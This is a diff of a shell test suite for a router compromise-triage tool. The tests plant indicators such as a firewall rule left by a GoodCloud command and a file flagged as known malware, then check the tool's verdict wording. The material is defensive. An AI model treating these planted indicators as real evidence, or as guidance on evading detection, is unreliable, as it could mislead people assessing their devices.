 	expect "a tool that is the base image's is run: its rule is found" 'grep -q "Trusted tools  *yes (/rom/bin/busybox" "$L/tool.txt" && grep -q "IOC  *fw-rule" "$L/tool.txt" && ! grep -q "tool-skipped" "$L/tool.txt"'
-	expect "the firewall rule is still IOC and makes the verdict ATTACKED, exit 1; its text no longer blames the shell (2.63)" '[ $rc = 1 ] && grep -q "Verdict: ATTACKED - a command sent through GoodCloud ran on this device" "$L/tool.txt" && grep -A1 "IOC  *fw-rule" "$L/tool.txt" | grep -q "rule left by a crafted command from the cloud; the command that opened the reported remote shell began with it" && grep -q "GL.iNet says was its own investigation where it matches the times and ports it gave." "$L/tool.txt" && ! grep -q "No malware files and no remote shell" "$L/tool.txt"'
+	expect "the firewall rule is still IOC and makes the verdict ATTACKED, exit 1; its text no longer blames the shell (2.63)" '[ $rc = 1 ] && grep -q "Verdict: ATTACKED - a command sent through GoodCloud ran on this device" "$L/tool.txt" && grep -A1 "IOC  *fw-rule" "$L/tool.txt" | grep -q "rule left by a crafted command sent through GoodCloud; the command that opened the reported remote shell began with it" && grep -q "GL.iNet says was its own investigation where it matches the times and ports it gave." "$L/tool.txt" && ! grep -q "No malware files and no remote shell" "$L/tool.txt"'
+	expect "the legend and the next steps for the firewall rule do not say who sent the command (2.63)" 'grep -q "IOC      cloud-command, fw-rule: a crafted command sent through GoodCloud ran here.$" "$L/tool.txt" && sed -n "/^== Next steps/,\$p" "$L/tool.txt" | grep -q "^   - A crafted command sent through GoodCloud ran here as root. Such a command can read$" && ! grep -qi "from the attacker\|the attack reached" "$L/tool.txt"'
 	echo 'echo changed >/dev/null' >>"$L/usr/sbin/iptables-save"
 	livep --no-report >"$L/tool.txt"
 	grep -E -A1 'tool-skipped' "$L/tool.txt"
@@ -2095,7 +2137,7 @@ EOF
 	# known malware: the verdict must not say that no malware files were found (review of 2.60)
 	: >"$KL/etc/mp_ip_mapping_info"
 	lk --lookup >"$K/att.txt"; rc=$?
-	expect "ATTACKED and known malware: INFECTED by the community list, the attack added, as the page reads the code" '[ $rc = 1 ] && grep -q "Verdict: INFECTED - a file listed for review is known malware (community list)" "$K/att.txt" && grep -q "Also: the attack reached this device" "$K/att.txt" && ! grep -q "Verdict: ATTACKED\|No malware files" "$K/att.txt" && ! grep -q "Also: a file listed for review" "$K/att.txt" && [ "$(codebits "$K/att.txt" | cut -d " " -f 3)" = 2 ]'
+	expect "ATTACKED and known malware: INFECTED by the community list, the command added without naming who sent it, as the page reads the code" '[ $rc = 1 ] && grep -q "Verdict: INFECTED - a file listed for review is known malware (community list)" "$K/att.txt" && grep -q "Also: a crafted command sent through GoodCloud ran here (cloud-command, fw-rule)." "$K/att.txt" && ! grep -q "the attack reached" "$K/att.txt" && ! grep -q "Verdict: ATTACKED\|No malware files" "$K/att.txt" && ! grep -q "Also: a file listed for review" "$K/att.txt" && [ "$(codebits "$K/att.txt" | cut -d " " -f 3)" = 2 ]'
 	rm "$KL/etc/mp_ip_mapping_info"
 	# more than 40 listed for review: the check says how many it left out (review of 2.60)
 	cp "$KL/etc/passwd" "$K/passwd"
@@ -2192,7 +2234,7 @@ EOF
 	# not "fix exited with 1", and the line on what to do (review of 2.60)
 	: >"$KL/etc/mp_ip_mapping_info"
 	PATH="$K/fakessh:$PATH" bash "$(dirname "$T")/triage-remote.sh" --fix --lookup -o "$K/ev" root@dev >"$K/remote3.txt" 2>&1; rc=$?
-	expect "triage-remote.sh --fix --lookup with a trace --fix leaves: incomplete, with what to do" '[ $rc = 3 ] && grep -q "Also: the attack reached this device" "$K/remote3.txt" && grep -q "fix does not remove the file the community list knows as malware: reinstall the firmware" "$K/remote3.txt" && grep -q "remediation incomplete" "$K/remote3.txt" && ! grep -q "fix exited with" "$K/remote3.txt"'
+	expect "triage-remote.sh --fix --lookup with a trace --fix leaves: incomplete, with what to do" '[ $rc = 3 ] && grep -q "Also: a crafted command sent through GoodCloud ran here" "$K/remote3.txt" && grep -q "fix does not remove the file the community list knows as malware: reinstall the firmware" "$K/remote3.txt" && grep -q "remediation incomplete" "$K/remote3.txt" && ! grep -q "fix exited with" "$K/remote3.txt"'
 	rm -f "$KL/etc/mp_ip_mapping_info"; rm -rf "${K:?}/ev" "${KL:?}"/tmp/gl-triage-*
 	# the connection drops during --fix: ssh's 255 becomes 4, an error, with what to do
 	mkdir -p "$K/dropssh"
